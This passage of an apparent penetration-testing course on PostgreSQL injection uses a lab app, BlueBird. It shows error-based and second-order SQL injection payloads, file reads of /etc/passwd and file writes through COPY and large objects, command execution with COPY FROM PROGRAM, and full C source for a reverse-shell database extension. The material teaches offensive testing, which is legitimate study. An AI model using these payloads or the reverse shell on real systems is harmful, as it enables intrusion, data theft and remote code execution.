+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">' and 1=CAST((SELECT table_name FROM information_schema.tables LIMIT 1) as INT)--@bluebird.htb
+</span></code></pre></div><p>Or you could use <a href="https://www.postgresql.org/docs/9.1/sql-expressions.html#SYNTAX-AGGREGATES" target="_blank" rel="noopener noreferrer">STRING_AGG</a> to select all table names at once like this:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">' and 1=CAST((SELECT STRING_AGG(table_name,'</span>,<span class="hljs-string">') FROM information_schema.tables LIMIT 1) as INT)--@bluebird.htb
+</span></code></pre></div><p>If it is possible to <code>stack queries</code> in the specific <code>SQL injection</code> vulnerability you are targetting, you can even use <a href="https://www.postgresql.org/docs/9.4/functions-xml.html" target="_blank" rel="noopener noreferrer">XML functions</a> to dump entire tables or databases at once like this:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">';SELECT CAST(CAST(QUERY_TO_XML('</span><span class="hljs-keyword">SELECT</span> <span class="hljs-operator">*</span> <span class="hljs-keyword">FROM</span> posts LIMIT <span class="hljs-number">2</span><span class="hljs-string">',TRUE,TRUE,'') AS TEXT) AS INT)--@bluebird.htb
+</span></code></pre></div><p><img class="md-image" src="../../assets/media/7a/7a5c8d3f24608750.webp" alt="BlueBird error page with SQL error showing invalid input syntax for integer. Includes attempted SQL injection with XML data output and a Java stack trace." width="1591" height="723" loading="lazy" decoding="async" data-full="../../assets/media/7a/7a5c8d3f24608750.webp" data-caption="BlueBird error page with SQL error showing invalid input syntax for integer. Includes attempted SQL injection with XML data output and a Java stack trace."></p>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Second-Order SQL Injection<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-8-h2-1" class="anchored">Introduction</h2>
+<p><code>Second-order SQL injection</code> is a type of <code>SQL injection</code> where <code>user-input</code> is <code>stored</code> by the application and then later used in a <code>SQL</code> query unsafely. This type of vulnerability can be harder to spot, because it usually requires interacting with seperate application functionalities to store and then use the data.</p>
+<h2 id="section-8-h2-2" class="anchored">Expanding on the SQL injection in /profile</h2>
+<p>In this section we will take a closer look at the third SQLi vulnerability that we identified in the <code>Identifying Vulnerabilities</code> sections:</p>
+<div class="code-block"><div class="code-head"><span>java</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-java"><span class="hljs-comment">// ProfileController.java</span>
+
+<span class="hljs-meta">@GetMapping({"/profile/{id}"})</span>
+<span class="hljs-keyword">public</span> <span class="hljs-type">String</span> <span class="hljs-title function_">profile</span><span class="hljs-params">(<span class="hljs-meta">@PathVariable</span> <span class="hljs-type">int</span> id, Model model, HttpServletResponse response)</span> <span class="hljs-keyword">throws</span> IOException {
+    String sql;
+    User user;
+    <span class="hljs-keyword">try</span> {
+        sql = <span class="hljs-string">"SELECT username, name, description, email, id FROM users WHERE id = ?"</span>;
+        user = (User)<span class="hljs-built_in">this</span>.jdbcTemplate.queryForObject(sql, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[]{id}, <span class="hljs-keyword">new</span> <span class="hljs-title class_">BeanPropertyRowMapper</span>(User.class));
+    } <span class="hljs-keyword">catch</span> (Exception var8) {
+        response.sendRedirect(<span class="hljs-string">"/"</span>);
+        <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;
+    }
+
+    sql = <span class="hljs-string">"SELECT text, to_char(posted_at, 'dd.mm.yyyy, hh:mi') as posted_at_nice, username, name, author_id FROM posts JOIN users ON posts.author_id = users.id WHERE email = '"</span> + user.getEmail() + <span class="hljs-string">"' ORDER BY posted_at DESC"</span>;
+    <span class="hljs-type">List</span> <span class="hljs-variable">posts</span> <span class="hljs-operator">=</span> <span class="hljs-built_in">this</span>.jdbcTemplate.queryForList(sql);
+    model.addAttribute(<span class="hljs-string">"user"</span>, user);
+    model.addAttribute(<span class="hljs-string">"posts"</span>, posts);
+    <span class="hljs-type">UserDetailsImpl</span> <span class="hljs-variable">userDetails</span> <span class="hljs-operator">=</span> (UserDetailsImpl)SecurityContextHolder.getContext().getAuthentication().getPrincipal();
+    model.addAttribute(<span class="hljs-string">"userDetails"</span>, userDetails);
+    <span class="hljs-keyword">return</span> <span class="hljs-string">"profile"</span>;
+}
+</code></pre></div><p>In this function, two queries are made:</p>
+<ol>
+<li>The first selects the <code>username</code>, <code>name</code>, <code>description</code>, <code>email</code> and <code>id</code> values from <code>users</code> where <code>id</code> matches <code>{id}</code> in the path. These values are then used to initialize a <code>User</code> object.</li>
+<li>The second query selects <code>posts</code> made by the <code>user</code> whose <code>email</code> matches the <code>email</code> of the <code>User</code> object we just created.</li>
+</ol>
+<p>Even though the <code>email</code> we use in the second query came from the database as a result of the first query, this is still unsafe since it is concatenated into the query. If we can find a way to set the value of <code>email</code> for a known <code>id</code>, then we should be able to exploit a <code>second-order SQL injection</code>.</p>
+<p>So let's do a little bit of <code>input tracing</code>, and find out where/if we can set the value of <code>email</code>. To update a value in SQL, you have to use the <code>UPDATE</code> keyword, so we can grep for this in the project:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">grep -irnE 'UPDATE.*email'
+com/bmdyy/bluebird/controller/ProfileController.java:70:               sql = "UPDATE users SET name = ?, description = ?, email = ?";
+com/bmdyy/bluebird/controller/ProfileController.java:85:                  this.jdbcTemplate.update(sql, new Object[]{name, description, email, passwordHash, userDetails.getId()});
+com/bmdyy/bluebird/controller/ProfileController.java:87:                  this.jdbcTemplate.update(sql, new Object[]{name, description, email, userDetails.getId()});
+</code></pre></div><p>The results show an <code>UPDATE</code> query which seems to include <code>email</code>. Taking a closer look, we find the line in <code>editProfilePOST()</code> which maps to <code>POST</code> requests to <code>/profile/edit</code>. This function lets us edit the user details of the user we are logged in as, including the <code>email</code>.</p>
+<div class="code-block"><div class="code-head"><span>java</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-java"><span class="hljs-meta">@PostMapping({"/profile/edit"})</span>
+<span class="hljs-keyword">public</span> <span class="hljs-type">void</span> <span class="hljs-title function_">editProfilePOST</span><span class="hljs-params">(<span class="hljs-meta">@RequestParam</span> String name, <span class="hljs-meta">@RequestParam</span> String description, <span class="hljs-meta">@RequestParam</span> String email, <span class="hljs-meta">@RequestParam(required = false)</span> String password, <span class="hljs-meta">@RequestParam(required = false)</span> String repeatPassword, HttpServletResponse response)</span> <span class="hljs-keyword">throws</span> IOException {
+&lt;SNIP&gt;
+    sql = <span class="hljs-string">"UPDATE users SET name = ?, description = ?, email = ?"</span>;
+&lt;SNIP&gt;
+    sql = sql + <span class="hljs-string">" WHERE id = ?"</span>;
+&lt;SNIP&gt;
+    <span class="hljs-built_in">this</span>.jdbcTemplate.update(sql, <span class="hljs-keyword">new</span> <span class="hljs-title class_">Object</span>[]{name, description, email, userDetails.getId()});
+&lt;SNIP&gt;
+}
+</code></pre></div><p>At this point we have confirmed that we can control the value of email, and that this in turn will be passed into the vulnerable SQL query (<code>second-order</code>). One important thing to note is that in <code>editProfilePOST()</code> the <code>SQL</code> query to update the user's <code>email</code> is <code>parameterized</code>. There is no <code>SQL</code> injection vulnerability in this query.</p>
+<h2 id="section-8-h2-3" class="anchored">Exploiting Second-Order SQL Injection</h2>
+<p>With the vulnerability identified, exploiting <code>second-order SQL injection</code> is no different than regular <code>SQL injection</code>, except that setting the payload and 'running' the payload are <code>two</code> seperate requests.</p>
+<p>First things first, we need to log into <code>BlueBird</code> and head on over to <code>/profile/edit</code> so that we can set our user's <code>email</code>.</p>
+<p><img class="md-image" src="../../assets/media/7b/7b3ea6556eb94bf5.webp" alt="BlueBird edit profile page with fields for username, name, description, email, new password, and repeat new password. Includes &quot;Update Details&quot; button." width="1600" height="810" loading="lazy" decoding="async" data-full="../../assets/media/7b/7b3ea6556eb94bf5.webp" data-caption="BlueBird edit profile page with fields for username, name, description, email, new password, and repeat new password. Includes &quot;Update Details&quot; button."></p>
+<p>Since our <code>email/payload</code> will be used in <code>/profile/{id}</code>, we need to keep in mind the <code>SQL</code> query that we will be injecting into:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">SELECT</span> text, to_char(posted_at, <span class="hljs-string">'dd.mm.yyyy, hh:mi'</span>) <span class="hljs-keyword">as</span> posted_at_nice, username, name, author_id <span class="hljs-keyword">FROM</span> posts <span class="hljs-keyword">JOIN</span> users <span class="hljs-keyword">ON</span> posts.author_id <span class="hljs-operator">=</span> users.id <span class="hljs-keyword">WHERE</span> email <span class="hljs-operator">=</span> <span class="hljs-string">'" + user.getEmail() + "'</span> <span class="hljs-keyword">ORDER</span> <span class="hljs-keyword">BY</span> posted_at <span class="hljs-keyword">DESC</span>
+</code></pre></div><p>Since a list of posts is returned, one option would be to use <code>union-based SQL injection</code> to easily exfiltrate data with a payload like:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">' UNION SELECT 1,2,3,4,5--
+</span></code></pre></div><p>We can enter this payload and click <code>Update Details</code> to 'set' the payload, and then load our users <code>Profile</code> page so that it will be triggered.</p>
+<p><img class="md-image" src="../../assets/media/b0/b06d068449800279.webp" alt="Terminal showing PostgreSQL log with a SQL error. Includes an attempted SQL injection using UNION SELECT 1,2,3,4,5--." width="1600" height="277" loading="lazy" decoding="async" data-full="../../assets/media/b0/b06d068449800279.webp" data-caption="Terminal showing PostgreSQL log with a SQL error. Includes an attempted SQL injection using UNION SELECT 1,2,3,4,5--."></p>
+<p>Unfortunately, this exact payload will result in a <code>SQL error</code>, but we can easily troubleshoot it. Taking another look at the error message in the log file we can see that <code>type character varying and integer cannot be matched</code>:</p>
+<p><img class="md-image" src="../../assets/media/c2/c27f99c30b8ecee7.webp" alt="Terminal showing PostgreSQL log with an error: &quot;UNION types character varying and integer cannot be matched.&quot; Includes attempted SQL injection using UNION SELECT 1,2,3,4,5--." width="1600" height="274" loading="lazy" decoding="async" data-full="../../assets/media/c2/c27f99c30b8ecee7.webp" data-caption="Terminal showing PostgreSQL log with an error: &quot;UNION types character varying and integer cannot be matched.&quot; Includes attempted SQL injection using UNION SELECT 1,2,3,4,5--."></p>
+<p>What this means is that some of the columns are supposed to be <code>VARCHAR</code> and we tried to union with 5 <code>INTEGER</code> values. There are multiple ways we can figure out which ones are supposed to be which, the easiest way being to look at the full query listed in the error message and deduce the types. The columns <code>text, posted_at_nice, username and name</code> are all likely to be <code>VARCHAR</code> whereas <code>author_id</code> is probably an <code>INTEGER</code>. We can test this theory by modifying our payload to <code>' UNION SELECT '1','2','3','4',5--</code> and trying again:</p>
+<p><img class="md-image" src="../../assets/media/b8/b893296c8b672ae2.webp" alt="BlueBird profile page for user &quot;pentest&quot; with sidebar navigation. Displays user details and security trends like SQL Injection. Includes &quot;Edit Profile&quot; button." width="1442" height="719" loading="lazy" decoding="async" data-full="../../assets/media/b8/b893296c8b672ae2.webp" data-caption="BlueBird profile page for user &quot;pentest&quot; with sidebar navigation. Displays user details and security trends like SQL Injection. Includes &quot;Edit Profile&quot; button."></p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Reading and Writing Files<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-9-h2-1" class="anchored">Introduction</h2>
+<p>Next, we will be looking at techniques we can use when exploiting <code>SQL injections</code> that specifically target <code>PostgreSQL</code> databases.</p>
+<p>In this section, we'll take a look at two methods we can use for reading and writing files to and from the server, and then we'll cover an interactive example in <code>BlueBird</code> to practice.</p>
+<h2 id="section-9-h2-2" class="anchored">Method 1: COPY</h2>
+<p>The first method for interacting with files on the server via a <code>PostgreSQL injection</code> is making use of the built in <a href="https://www.postgresql.org/docs/current/sql-copy.html" target="_blank" rel="noopener noreferrer">COPY</a> command. The intended use of this command is to import/export tables, but we can use it to read pretty much anything. The file operations run on the system as the <code>postgres</code> user though, so keep in mind that it's only possible to read/write files according to the user's permissions.</p>
+<h4>Reading Files</h4>
+<p>To read a file from the filesystem, we can use the <code>COPY FROM</code> syntax to <code>copy</code> data from a file into a table in the database. To make things easy, we can create a temporary table with one text column, copy the contents of our target file into it and then drop it after selecting the contents like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# CREATE TABLE tmp (t TEXT);
+CREATE TABLE
+bluebird=# COPY tmp FROM '/etc/passwd';
+COPY 59
+bluebird=# SELECT * FROM tmp LIMIT 5;
+                        t                        
+-------------------------------------------------
+ root:x:0:0:root:/root:/usr/bin/zsh
+ daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+ bin:x:2:2:bin:/bin:/usr/sbin/nologin
+ sys:x:3:3:sys:/dev:/usr/sbin/nologin
+ sync:x:4:65534:sync:/bin:/bin/sync
+(5 rows)
+
+bluebird=# DROP TABLE tmp;
+DROP TABLE
+</code></pre></div><p>One issue with using <code>COPY</code> to read files, is that it expects data to be seperated into columns. By default it treats <code>\t</code> as a column, so if you try to read a file like <code>/etc/hosts</code> you will run into this error:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# COPY tmp FROM '/etc/hosts';
+ERROR:  extra data after last expected column
+CONTEXT:  COPY tmp, line 1: "127.0.0.1  localhost"
+</code></pre></div><p>Unfortunately there is no perfect solution to getting around this, but what we can do is change the <code>delimiter</code> from <code>\t</code> to some character that is unlikely to appear in the data like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# COPY tmp FROM '/etc/hosts' DELIMITER E'\x07';
+COPY 7
+bluebird=# SELECT * FROM tmp;
+                             t                              
+------------------------------------------------------------
+ 127.0.0.1       localhost
+ 127.0.1.1       kali
+<span class="hljs-meta prompt_"> 
+ # </span><span class="language-bash">The following lines are desirable <span class="hljs-keyword">for</span> IPv6 capable hosts</span>
+ ::1     localhost ip6-localhost ip6-loopback
+ ff02::1 ip6-allnodes
+ ff02::2 ip6-allrouters
+(7 rows)
+</code></pre></div><h4>Writing Files</h4>
+<p>Writing files using <code>COPY</code> works very similarly- instead of <code>COPY FROM</code> we will use <code>COPY TO</code> to copy data from a table into a file. It is a good idea to use a temporary table to avoid leaving traces behind.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# CREATE TABLE tmp (t TEXT);
+CREATE TABLE
+bluebird=# INSERT INTO tmp VALUES ('To hack, or not to hack, that is the question');
+INSERT 0 1
+bluebird=# COPY tmp TO '/tmp/proof.txt';
+COPY 1
+bluebird=# DROP TABLE tmp;
+DROP TABLE
+bluebird=# exit
+
+cat /tmp/proof.txt 
+To hack, or not to hack, that is the question
+</code></pre></div><p>Since all data is put into one column, there is no issue with delimiters when it comes to writing files.</p>
+<h4>Permissions</h4>
+<p>In order to use <code>COPY</code> to read/write files, the user must either have the <a href="https://www.postgresql.org/docs/11/default-roles.html" target="_blank" rel="noopener noreferrer">pg_read_server_files / pg_write_server_files</a> role respectively, or be a superuser.</p>
+<p>Checking if a user is a superuser is quite straightforward and can be easily tested in blind injection scenarios:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# SELECT current_setting('is_superuser');
+ current_setting 
+-----------------
+ on
+(1 row)
+</code></pre></div><p>Checking if a user has a specific role is not so simple. Locally we could run <code>\du</code>, but through an injection we would need something like:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# SELECT r.rolname, ARRAY(SELECT b.rolname FROM pg_catalog.pg_auth_members m JOIN pg_catalog.pg_roles b ON (m.roleid = b.oid) WHERE m.member = r.oid) as memberof FROM pg_catalog.pg_roles r WHERE r.rolname='fileuser';
+ rolname  |        memberof        
+----------+------------------------
+ fileuser | {pg_read_server_files}
+(1 row)
+</code></pre></div><h2 id="section-9-h2-3" class="anchored">Method 2: Large Objects</h2>
+<p>The second method for dealing with files is with <a href="https://www.postgresql.org/docs/current/largeobjects.html" target="_blank" rel="noopener noreferrer">large objects</a>. This is a bit trickier than the <code>COPY</code> function, but at the same time it is a very powerful feature.</p>
+<h4>Reading Files</h4>
+<p>To read a file, we should first use <code>lo_import</code> to load the file into a new <code>large object</code>. This command should return the <code>object ID</code> of the large object which we will need to reference later on.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# SELECT lo_import('/etc/passwd');
+ lo_import 
+-----------
+     16513
+(1 row)
+</code></pre></div><p>Once the file is imported we should get an <code>object ID</code>. The file will be stored in the <code>pg_largeobjects</code> table as a hexstring. If the size of the file is larger than <code>2kB</code>, the <code>large object</code> will be split up into <code>pages</code> each <code>2kB</code> large (<code>4096</code> characters when hex encoded). We can get the contents with <code>lo_get(&lt;object id&gt;)</code>:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# SELECT lo_get(16513);
+&lt;SNIP&gt;\x726f6f743a783a303a303a726f6f743a2...&lt;SNIP&gt;
+</code></pre></div><p>Alternatively, you can select data directly from <code>pg_largeobject</code>, but this requires specifying the page numbers as well:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# SELECT data FROM pg_largeobject WHERE loid=16513 AND pageno=0;
+bluebird=# SELECT data FROM pg_largeobject WHERE loid=16513 AND pageno=1;
+&lt;SNIP&gt;
+</code></pre></div><p>Once we've obtained the hexstring, we can convert it back using <code>xxd</code> like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo 726f6f743&lt;SNIP&gt; | xxd -r -p
+root:x:0:0:root:/root:/usr/bin/zsh
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nolog
+&lt;SNIP&gt;
+</code></pre></div><p>Unfortunately, it's not possible to specify an <code>object ID</code> when creating the large object, so it does make things harder if you are doing this blindly. One thing you could do is select all <code>object IDs</code> from the <code>pg_largeobject</code> table and figure out which one is yours:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# SELECT DISTINCT loid FROM pg_largeobject;
+ loid  
+-------
+ 16515
+(1 row)
+</code></pre></div><h4>Writing Files</h4>
+<p>Writing files using <code>large objects</code> is a very similar process. Essentially we will create a large object, insert hex-encoded data <code>2kb</code> at a time and then export the large object to a file on disk.</p>
+<p>First we need to prepare the file we want to upload by splitting it up into <code>2kb</code> chunks:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">split -b 2048 /etc/passwd
+ls -l
+total 8
+-rw-r--r-- 1 kali kali 2048 Feb 25 06:52 xaa
+-rw-r--r-- 1 kali kali 1328 Feb 25 06:52 xab
+</code></pre></div><p>We'll convert each chunk (<code>xaa,xab,...</code>) into hex-strings like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">xxd -ps -c 99999999999 xaa
+726f6f743a783a303a303a726&lt;SNIP&gt;
+</code></pre></div><p>Once that's ready, we can create a <code>large object</code> with a known <code>object ID</code> with <code>lo_create</code>, then insert the hex-encoded data one page at a time into <code>pg_largeobject</code>, export the <code>large object</code> by <code>object ID</code> to a specific path with <code>lo_export</code> and then finally delete the object from the database with <code>lo_unlink</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# SELECT lo_create(31337);
+ lo_create 
+-----------
+     31337
+(1 row)
+
+bluebird=# INSERT INTO pg_largeobject (loid, pageno, data) VALUES (31337, 0, DECODE('726f6f74&lt;SNIP&gt;6269','HEX'));
+INSERT 0 1
+bluebird=# INSERT INTO pg_largeobject (loid, pageno, data) VALUES (31337, 1, DECODE('6e2f626173&lt;SNIP&gt;96e0a','HEX'));
+INSERT 0 1
+bluebird=# SELECT lo_export(31337, '/tmp/passwd');
+ lo_export 
+-----------
+         1
+(1 row)
+
+bluebird=# SELECT lo_unlink(31337);
+ lo_unlink 
+-----------
+         1
+(1 row)
+
+bluebird=# exit
+
+head /tmp/passwd
+root:x:0:0:root:/root:/usr/bin/zsh
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x:4:65534:sync:/bin:/bin/sync
+games:x:5:60:games:/usr/games:/usr/sbin/nologin
+man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+</code></pre></div><p>Depending on user permissions, the <code>INSERT</code> queries may fail. In that case you could try using <code>lo_put</code> as it is described in the <a href="https://www.postgresql.org/docs/current/lo-funcs.html" target="_blank" rel="noopener noreferrer">documentation</a>:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# SELECT lo_put(31337, 0, 'this is a test');
+ lo_put 
+--------
+ 
+(1 row)
+</code></pre></div><h4>Permissions</h4>
+<p>Any user can create or unlink large objects, but importing, exporting or updating the values require the user to either be a superuser, or to have explicit permissions granted. You may read more about this <a href="https://www.postgresql.org/docs/current/lo-interfaces.html" target="_blank" rel="noopener noreferrer">here</a>.</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Command Execution<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-10-h2-1" class="anchored">Introduction</h2>
+<p>In this section we will take a look at two ways you can run commands via a <code>PostgreSQL injection</code>.</p>
+<h2 id="section-10-h2-2" class="anchored">Method 1: COPY</h2>
+<p>The first method makes use of the built-in <a href="https://www.postgresql.org/docs/current/sql-copy.html" target="_blank" rel="noopener noreferrer">COPY</a> command once again. As it turns out, aside from reading and writing files, <code>COPY</code> also lets us store data from a <code>program</code> in a table. What this means is that we can get <code>PostgreSQL</code> to run shell commands as the <code>postgres</code> user, store the results in a table, and read them out.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">bluebird=# CREATE TABLE tmp(t TEXT);
+CREATE TABLE
+bluebird=# COPY tmp FROM PROGRAM 'id';
+COPY 1
+bluebird=# SELECT * FROM tmp;
+                                   t                                    
+------------------------------------------------------------------------
+ uid=119(postgres) gid=124(postgres) groups=124(postgres),118(ssl-cert)
+(1 row)
+
+bluebird=# DROP TABLE tmp;
+DROP TABLE
+bluebird=# exit
+</code></pre></div><p>Interestingly enough, this functionality is assigned a CVE (<a href="https://nvd.nist.gov/vuln/detail/CVE-2019-9193" target="_blank" rel="noopener noreferrer">CVE-2019-9193</a>), however the PostgreSQL team issued a <a href="https://www.postgresql.org/about/news/cve-2019-9193-not-a-security-vulnerability-1935/" target="_blank" rel="noopener noreferrer">statement</a> that this is intended functionality and therefore not a security issue.</p>
+<h4>Permissions</h4>
+<p>In order to use <code>COPY</code> for remote code execution, the user must have the <a href="https://www.postgresql.org/docs/11/default-roles.html" target="_blank" rel="noopener noreferrer">pg_execute_server_program</a> role, or be a superuser.</p>
+<h2 id="section-10-h2-3" class="anchored">Method 2: PostgreSQL Extensions</h2>
+<p>A second, slightly more complicated way of running commands in <code>PostgreSQL</code> is by creating a <code>PostgreSQL extension</code>. <a href="https://www.postgresql.org/docs/current/external-extensions.html" target="_blank" rel="noopener noreferrer">Extensions</a> are libraries that can be loaded into <code>PostgreSQL</code> to add custom functionalities.</p>
+<p>As an example, we will walk through compiling and using the following custom <code>C</code> extension for <code>PostgreSQL</code> that returns a <code>reverse shell</code> as the <code>postgres</code> user:</p>
+<div class="code-block"><div class="code-head"><span>c</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-c"><span class="hljs-comment">// Reverse Shell as a Postgres Extension</span>
+<span class="hljs-comment">// William Moody (@bmdyy)</span>
+<span class="hljs-comment">// 08.02.2023</span>
+
+<span class="hljs-comment">// CREATE FUNCTION rev_shell(text, integer) RETURNS integer AS '.../pg_rev_shell', 'rev_shell' LANGUAGE C STRICT;</span>
+<span class="hljs-comment">// SELECT rev_shell('127.0.0.1', 443);</span>
+<span class="hljs-comment">// DROP FUNCTION rev_shell;</span>
+
+<span class="hljs-comment">// sudo apt install postgresql-server-dev-&lt;version&gt;</span>
+<span class="hljs-comment">// gcc -I$(pg_config --includedir-server) -shared -fPIC -o pg_rev_shell.so pg_rev_shell.c</span>
+
+<span class="hljs-meta">#<span class="hljs-keyword">include</span> <span class="hljs-string">&lt;sys/socket.h&gt;</span></span>
+<span class="hljs-meta">#<span class="hljs-keyword">include</span> <span class="hljs-string">&lt;arpa/inet.h&gt;</span></span>
+<span class="hljs-meta">#<span class="hljs-keyword">include</span> <span class="hljs-string">&lt;unistd.h&gt;</span></span>
+<span class="hljs-meta">#<span class="hljs-keyword">include</span> <span class="hljs-string">&lt;stdio.h&gt;</span></span>
+
+<span class="hljs-meta">#<span class="hljs-keyword">include</span> <span class="hljs-string">"postgres.h"</span></span>
+<span class="hljs-meta">#<span class="hljs-keyword">include</span> <span class="hljs-string">"fmgr.h"</span></span>
+<span class="hljs-meta">#<span class="hljs-keyword">include</span> <span class="hljs-string">"utils/builtins.h"</span></span>
+
+PG_MODULE_MAGIC;
+
+PG_FUNCTION_INFO_V1(rev_shell);
+
+Datum
+<span class="hljs-title function_">rev_shell</span><span class="hljs-params">(PG_FUNCTION_ARGS)</span>
+{
+    <span class="hljs-comment">// Get arguments</span>
+    <span class="hljs-type">char</span> *LHOST = text_to_cstring(PG_GETARG_TEXT_PP(<span class="hljs-number">0</span>));
+    int32 LPORT = PG_GETARG_INT32(<span class="hljs-number">1</span>);
+
+    <span class="hljs-comment">// Define necessary struct</span>
+    <span class="hljs-class"><span class="hljs-keyword">struct</span> <span class="hljs-title">sockaddr_in</span> <span class="hljs-title">serv_addr</span>;</span>
+    serv_addr.sin_family = AF_INET;
+    serv_addr.sin_port = htons(LPORT); <span class="hljs-comment">// LPORT</span>
+    inet_pton(AF_INET, LHOST, &amp;serv_addr.sin_addr); <span class="hljs-comment">// LHOST</span>
+
+    <span class="hljs-comment">// Connect to target</span>
+    <span class="hljs-type">int</span> sock = socket(AF_INET, SOCK_STREAM, <span class="hljs-number">0</span>);
+    <span class="hljs-type">int</span> client_fd = connect(sock, (<span class="hljs-keyword">struct</span> sockaddr*)&amp;serv_addr, <span class="hljs-keyword">sizeof</span>(serv_addr));
+
+    <span class="hljs-comment">// Redirect STDOUT/IN/ERR to connection</span>
+    dup2(sock, <span class="hljs-number">0</span>);
+    dup2(sock, <span class="hljs-number">1</span>);
+    dup2(sock, <span class="hljs-number">2</span>);
+
+    <span class="hljs-comment">// Start interactive /bin/sh</span>
+    execve(<span class="hljs-string">"/bin/sh"</span>, <span class="hljs-literal">NULL</span>, <span class="hljs-literal">NULL</span>);
+
+    PG_RETURN_INT32(<span class="hljs-number">0</span>);
+}
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: This specific exploit targets PostgreSQL running on <code>Linux</code>. The process for writing and compiling an exploit for <code>Windows</code> is very similar, it just requires different API calls and compiling to a DLL.</p>
+    </div>
+</div>
